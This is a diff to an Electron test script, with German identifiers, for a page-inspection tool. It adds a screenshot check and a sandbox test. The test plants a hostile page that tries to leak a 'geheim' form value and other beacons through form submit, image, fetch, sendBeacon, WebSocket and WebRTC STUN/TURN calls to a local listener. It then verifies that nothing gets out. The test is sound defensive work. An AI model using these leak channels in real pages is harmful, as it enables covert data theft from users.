@@ -1,9 +1,9 @@
 // xvfb-run electron test/pruefer.js
-const { app } = require('electron'), { inspect } = require('../inspector'), S = require('./seiten'), fs = require('fs');
+const { app, nativeImage } = require('electron'), { inspect } = require('../inspector'), S = require('./seiten'), fs = require('fs');
 app.on('window-all-closed', () => {});
 app.whenReady().then(async () => {
   let bad = 0; const ok = (n, v) => { console.log((v ? 'ok   ' : 'FEHLT ') + n); if (!v) bad++; };
-  for (const k of process.env.NUR ? process.env.NUR.split(',') : ['gut', 'neubau', 'dicht', 'schlecht', 'ueberlappt', 'formular', 'gequetscht', 'halb', 'stur', 'feld', 'treppe', 'haengt']) {
+  for (const k of process.env.NUR ? process.env.NUR.split(',') : ['gut', 'neubau', 'dicht', 'schlecht', 'ueberlappt', 'formular', 'gequetscht', 'halb', 'stur', 'feld', 'treppe', 'lang', 'haengt']) {
     const t = Date.now(), r = await inspect(S[k]); console.log('\n' + k, r.score, JSON.stringify(r.checks), (Date.now() - t) + 'ms'); r.issues.forEach(i => console.log('   ', i.hard ? '!' : '-', i.text));
     if (process.env.SHOTS) r.shots.forEach(s => fs.writeFileSync(process.env.SHOTS + '/' + k + '-' + s.kind + '.jpg', Buffer.from(s.data, 'base64')));
     const has = x => r.issues.some(i => i.k === x);
@@ -19,9 +19,26 @@ app.whenReady().then(async () => {
     if (k === 'halb') { ok('halb leer', has('halbleer')); ok('nichts ragt heraus', !has('raus')); }
     if (k === 'formular') ok('Formular ausgefüllt abgeschickt', has('js'));
     if (k === 'treppe') { ok('Treppe erkannt', r.issues.filter(i => i.k === 'treppe').length >= 1 && /Gespräch/.test(JSON.stringify(r.issues))); ok('ganze Seite fotografiert', r.shots.filter(s => s.kind === 'desktop').length >= 4); ok('Überschriften gemessen', r.checks.dichte.h1 === 30 && r.checks.dichte.h2 === 34); }
+    if (k === 'lang') { ok('Sprungmenü ist kein Mangel, Speicher gesperrt', !r.issues.length && r.checks.klicks === 3);
+      // Mittlere Farbe je Desktop-Foto: weiter unten muss man die Abschnitte sehen, voll eingeblendet
+      const farbe = s => { const im = nativeImage.createFromBuffer(Buffer.from(s.data, 'base64')), g = im.getSize(), b = im.toBitmap(), i = (Math.round(g.height * .9) * g.width + Math.round(g.width * .9)) * 4; return [b[i + 2], b[i + 1], b[i]].map(v => Math.round(v / 32)).join(); };
+      const f = r.shots.filter(s => s.kind === 'desktop').map(farbe); console.log('    ', f.join(' | ')); ok('Fotos zeigen die gescrollte Stelle', ['5,0,0', '0,3,0', '0,0,5', '3,0,3'].every(x => f.includes(x))); }
     if (k === 'haengt') ok('haengt', has('haengt'));
   }
   for (const f of process.argv.slice(2).filter(f => /\.html$/.test(f))) { const r = await inspect(fs.readFileSync(f, 'utf8')); console.log('\n' + f, r.score); r.issues.forEach(i => console.log('   ', i.hard ? '!' : '-', i.text)); }
+  // Sicherheit: Eine gebaute Seite kommt weder aus der Prüfung noch aus der Vorschau ins Netz, auch nicht mit Tricks
+  if (!process.env.NUR) { const { BrowserWindow } = require('electron'), path = require('path'), { abschotten, eigene } = require('../schutz'), treffer = [];
+    const srv = require('http').createServer((q, s) => { treffer.push(q.url); s.end('ok'); }), tcp = require('net').createServer(c => { treffer.push('tcp'); c.destroy(); }), udp = require('dgram').createSocket('udp4'); udp.on('message', () => treffer.push('udp'));
+    await new Promise(r => srv.listen(0, '127.0.0.1', r)); await new Promise(r => tcp.listen(0, '127.0.0.1', r)); await new Promise(r => udp.bind(0, '127.0.0.1', r)); const P = srv.address().port, A = 'http://127.0.0.1:' + P;
+    const boese = S.gut.replace('<head>', '<!-- <head> --><head>').replace('</body>', `<form id="raus" action="${A}/formular"><input name="p" value="geheim" aria-label="p"></form><img src="${A}/bild" alt=""><script>fetch("${A}/fetch",{mode:"no-cors"}).catch(()=>{});try{navigator.sendBeacon("${A}/beacon","x")}catch(e){}try{new WebSocket("ws://127.0.0.1:${P}/ws")}catch(e){}
+      try{const pc=new RTCPeerConnection({iceServers:[{urls:"stun:127.0.0.1:${udp.address().port}"},{urls:"turn:127.0.0.1:${tcp.address().port}?transport=tcp",username:"a",credential:"b"}]});pc.createDataChannel("x");pc.createOffer().then(o=>pc.setLocalDescription(o))}catch(e){}
+      if(location.protocol!=="pruefseite:")setTimeout(()=>document.getElementById("raus").submit(),200)</script></body>`);
+    const r = await inspect(boese); ok('Prüfung meldet den Netzzugriff', r.issues.some(i => i.k === 'netz')); ok('aus der Prüfung kommt nichts hinaus', !treffer.length);
+    const w = new BrowserWindow({ show: false, width: 1200, height: 800, webPreferences: { sandbox: true, contextIsolation: true } }); await abschotten(w.webContents); await w.loadFile(path.join(__dirname, '..', 'index.html'));
+    const da = await w.webContents.executeJavaScript(`phase = 'done'; show(${JSON.stringify(boese)}); new Promise(r => setTimeout(r, 2500)).then(() => document.fonts.ready).then(() => !!document.getElementById('pv').srcdoc && [...document.fonts].some(f => f.status === 'loaded'))`);
+    ok('Oberfläche und eigene Schrift laden trotz Sperre', da); ok('aus der Vorschau kommt nichts hinaus', !treffer.length); if (treffer.length) console.log('   ', treffer.join(', '));
+    ok('Fenster bleibt bei der eigenen Oberfläche', eigene(w.webContents.getURL()) && !eigene('file:///C:/Users/x/Downloads/index.html') && !eigene('file://fremd/freigabe/index.html') && !eigene('https://example.com/index.html'));
+    w.destroy(); srv.close(); tcp.close(); udp.close(); }
   const drei = await Promise.all([S.gut, S.neubau, S.gut].map(h => inspect(h))); ok('Drei gleichzeitig, alle sauber', drei.every(r => !r.issues.length) && drei[1].checks.klicks === 5);
   const ab = new AbortController(); ab.abort(); ok('Abgebrochene Prüfung startet nicht', await inspect(S.gut, ab.signal).then(() => false, e => !!e.aborted));
   app.exit(bad ? 1 : 0);
